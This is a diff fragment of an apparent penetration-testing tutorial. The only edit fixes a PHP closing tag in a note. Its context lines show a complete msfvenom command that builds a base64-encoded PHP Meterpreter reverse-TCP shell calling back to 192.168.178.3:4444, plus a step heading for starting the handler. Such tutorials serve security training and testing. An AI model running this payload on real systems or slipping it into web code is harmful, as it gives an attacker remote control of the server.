@@ -4,7 +4,7 @@
 
 `msfvenom -p php/meterpreter/reverse_tcp LHOST=192.168.178.3 LPORT=4444 -e php/base64 -f raw > /root/Desktop/msfvenom.php`
 
-_**Note**: Don't forget to add "**<?php** " and " **>**" in to msfvenom.php file_
+_**Note**: Don't forget to add "**<?php** " and " **?>**" in to msfvenom.php file_
 
 **Step 2: Start the handler (via msfconsole)**
 ```
